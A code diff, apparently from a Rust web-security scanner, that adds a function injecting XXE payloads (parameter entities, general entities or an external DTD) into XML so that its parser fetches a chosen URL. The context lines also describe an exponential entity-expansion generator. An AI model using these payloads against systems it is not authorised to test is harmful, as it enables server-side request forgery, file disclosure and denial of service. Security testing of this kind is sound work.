@@ -170,6 +170,44 @@ pub fn xxe_probe_at(
     )
 }
 
+/// How a document makes the parser that reads it fetch a URL.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum XxeFetch {
+    /// A parameter entity. Parsers that were told to load no external
+    /// entities often load these still.
+    Parameter,
+    /// An entity used in the first value.
+    General,
+    /// The external subset of the document type declaration.
+    Dtd,
+}
+
+/// `body` with `url` as something its parser fetches `how`; `name` is a
+/// name the document does not use. None when it has a DOCTYPE of its own,
+/// which cannot be given an external subset.
+pub fn xxe_fetch_document(body: &str, how: XxeFetch, name: &str, url: &str) -> Option<String> {
+    let (base, doc, points) = xxe_points(body);
+    let &(vs, ve) = points.first()?;
+    let (head, rest) = base.split_at(ve);
+    Some(match how {
+        XxeFetch::Parameter => {
+            let declaration = format!("<!ENTITY % {name} SYSTEM \"{url}\">%{name};");
+            format!("{}{}", declare(&base[..vs], doc, &declaration), &base[vs..])
+        }
+        XxeFetch::General => {
+            let declaration = format!("<!ENTITY {name} SYSTEM \"{url}\">");
+            format!("{}&{name};{rest}", declare(head, doc, &declaration))
+        }
+        XxeFetch::Dtd => {
+            if find_doctype(&base, doc).is_some() {
+                return None;
+            }
+            let (before, after) = base.split_at(doc);
+            format!("{before}<!DOCTYPE foo SYSTEM \"{url}\">{after}")
+        }
+    })
+}
+
 /// burp.Zgij.java:108-150: the declarations whose first entity is the seed
 /// and whose following `depth` entities each reference the preceding one
 /// twice, so the top reference expands to the seed repeated 2^depth times.
